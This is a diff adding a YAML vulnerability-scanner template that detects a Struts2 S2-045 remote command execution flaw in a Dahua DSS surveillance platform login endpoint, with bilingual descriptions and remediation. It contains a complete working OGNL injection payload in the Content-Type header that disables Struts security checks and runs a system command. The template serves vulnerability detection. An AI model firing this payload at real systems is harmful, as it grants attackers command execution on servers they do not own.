@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0143
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /config/user_toLoginPage.action
+    Headers: 'Content-Type: %{(#nike=''multipart/form-data'').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context[''com.opensymphony.xwork2.ActionContext.container'']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd=''whoami'').(#iswin=(@java.lang.System@getProperty(''os.name'').toLowerCase().contains(''win''))).(#cmds=(#iswin?{''cmd.exe'',''/c'',#cmd}:{''/bin/bash'',''-c'',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - dahua
+  - struts2
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华DSS城市安防监控平台user_toLoginPage.action接口存在Struct2-045命令执行漏洞
+    Description: |-
+      大华DSS安防监控系统平台采用Apache Struts2作为网站应用框架。/config/user_toLoginPage.action接口存在远程命令执行漏洞，攻击者可以通过在上传文件时修改HTTP请求标头中的Content Type值来触发该漏洞，然后执行该漏洞。系统命令以获取服务器权限。
+      响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="dahua-DSS"
+  en:
+    Name: Dahua DSS City Security Surveillance Platform user_toLoginPage.action Endpoint Struct2-045 Command Execution Vulnerability
+    Description: |-
+      The Dahua DSS security surveillance system platform uses Apache Struts2 as its web application framework. The /config/user_toLoginPage.action endpoint has a remote command execution vulnerability. An attacker can trigger the vulnerability by modifying the Content-Type value in the HTTP request header when uploading a file, and then exploit it to execute system commands to obtain server privileges.
+      The response body contains the output of `whoami` (Windows account name) — the command execution result is echoed, which is hard evidence.
+      The echo signature is short; if the page itself contains the same text, a false positive is possible (manually verify the hit evidence); targets without echo should use out-of-band (oob) templates instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); call them in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="dahua-DSS"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
